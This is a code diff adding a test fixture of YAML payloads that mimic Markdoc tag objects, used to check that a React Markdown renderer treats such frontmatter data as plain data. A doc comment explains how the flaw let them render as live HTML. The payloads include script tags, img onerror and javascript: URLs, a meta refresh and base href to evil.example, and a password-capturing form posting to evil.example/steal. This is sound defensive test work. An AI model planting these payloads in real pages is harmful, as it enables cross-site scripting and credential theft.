@@ -285,3 +285,73 @@ export const CHART_CELL_PAYLOADS: readonly ChartCellPayload[] = [
     column: 'month',
   },
 ];
+
+/**
+ * Data that only looks like a Markdoc tag. Markdoc's React renderer takes any object whose
+ * `$$mdtype` is `"Tag"` for a tag (`Tag.isTag`): it creates an element named by its `name` (a
+ * renderer of `config.components` for a capitalised name), with its `attributes` as props and its
+ * `children` rendered the same way, and it does the same for such an object inside an attribute
+ * value. The value of a variable reaches it unchanged: `$markdoc.frontmatter` (YAML parsed by
+ * `parseYamlFrontmatter`, or the `frontmatter` prop), a `config.variables` or preset value, a
+ * partial's `variables`, and what a function returns (`default`). So with the untrusted setup the
+ * README gives (`presets={[untrustedPreset]} parseFrontmatter={parseYamlFrontmatter}`, also with
+ * `sanitize={strictSanitizePolicy}`), `{% $markdoc.frontmatter.x %}` with the script payload wrote
+ * `<script>alert(1)</script>` into the server HTML; the `dangerouslySetInnerHTML` payload put a
+ * live `<img onerror>` in the DOM of `<Md>`, the client `Md` and `MdStream`; an `id` read from it
+ * was written as `[object Object]`; a bad `name` threw "Element type is invalid", a bad `children`
+ * `children.map is not a function`, and a tag that holds itself overflowed the stack, each stopping
+ * the whole document. Markdoc's own attribute literals drop a `$$mdtype` key, so only variable data
+ * carries one.
+ *
+ * Such a value is plain data: it renders as nothing, like any other map (`PLAIN_DATA_YAML`), and
+ * the rest of the document renders. Each is the value as one line of YAML (flow style), written
+ * as `x: <yaml>` in a frontmatter; the tests read the same value through `parseYamlFrontmatter`
+ * for the other sources.
+ */
+export const TAG_SHAPE_PAYLOADS: ReadonlyArray<{ name: string; yaml: string }> = [
+  { name: 'a script element', yaml: '{$$mdtype: Tag, name: script, children: ["alert(1)"]}' },
+  { name: 'a script element, name in upper case', yaml: '{$$mdtype: Tag, name: SCRIPT, children: ["alert(1)"]}' },
+  { name: 'an iframe with srcDoc', yaml: '{$$mdtype: Tag, name: iframe, attributes: {srcDoc: "<script>alert(1)</script>"}}' },
+  {
+    name: 'a div with dangerouslySetInnerHTML',
+    yaml: '{$$mdtype: Tag, name: div, attributes: {dangerouslySetInnerHTML: {__html: "<img src=x onerror=alert(1)>"}}}',
+  },
+  { name: 'a meta refresh', yaml: '{$$mdtype: Tag, name: meta, attributes: {httpEquiv: refresh, content: "0;url=https://evil.example"}}' },
+  { name: 'a base element', yaml: '{$$mdtype: Tag, name: base, attributes: {href: "https://evil.example/"}}' },
+  {
+    name: 'a form with an input',
+    yaml: '{$$mdtype: Tag, name: form, attributes: {action: "https://evil.example/steal"}, children: [{$$mdtype: Tag, name: input, attributes: {name: password}}]}',
+  },
+  { name: 'a style element', yaml: '{$$mdtype: Tag, name: style, children: ["body { display: none }"]}' },
+  { name: 'an img with on* attributes', yaml: '{$$mdtype: Tag, name: img, attributes: {src: x, onerror: "alert(1)", onError: "alert(2)"}}' },
+  {
+    name: 'a link with a script URL and onClick',
+    yaml: '{$$mdtype: Tag, name: a, attributes: {href: "javascript:alert(1)", onClick: "alert(1)"}, children: [click]}',
+  },
+  { name: 'a built-in renderer by name (MdLink)', yaml: '{$$mdtype: Tag, name: MdLink, attributes: {href: "https://evil.example/"}, children: [Click]}' },
+  { name: 'a built-in renderer by name, without attributes or children (MdLink)', yaml: '{$$mdtype: Tag, name: MdLink}' },
+  { name: 'an inherited name (constructor)', yaml: '{$$mdtype: Tag, name: constructor, children: [x]}' },
+  { name: 'a name that is a map', yaml: '{$$mdtype: Tag, name: {a: 1}}' },
+  { name: 'a name that is a number', yaml: '{$$mdtype: Tag, name: 1, children: [x]}' },
+  { name: 'no name', yaml: '{$$mdtype: Tag, children: [x]}' },
+  { name: 'children that are a string', yaml: '{$$mdtype: Tag, name: span, children: x}' },
+  { name: 'children that are a map', yaml: '{$$mdtype: Tag, name: span, children: {a: 1}}' },
+  { name: 'no children', yaml: '{$$mdtype: Tag, name: span}' },
+  { name: 'attributes that are a string', yaml: '{$$mdtype: Tag, name: span, attributes: x, children: [y]}' },
+  {
+    name: 'a script tag shape in the children of a harmless one',
+    yaml: '{$$mdtype: Tag, name: span, children: [text, {$$mdtype: Tag, name: script, children: ["alert(1)"]}]}',
+  },
+  {
+    name: 'a script tag shape as an attribute value of a harmless one',
+    yaml: '{$$mdtype: Tag, name: span, attributes: {title: {$$mdtype: Tag, name: script, children: ["alert(1)"]}}, children: [x]}',
+  },
+  { name: 'a tag shape that holds itself (YAML alias)', yaml: '&self {$$mdtype: Tag, name: span, children: [loop, *self]}' },
+  {
+    name: 'tag shapes nested 200 deep',
+    yaml: `${'{$$mdtype: Tag, name: span, children: ['.repeat(200)}"deep"${']}'.repeat(200)}`,
+  },
+];
+
+/** Plain data with no tag shape: what a document renders in place of each payload. */
+export const PLAIN_DATA_YAML = '{plain: data}';
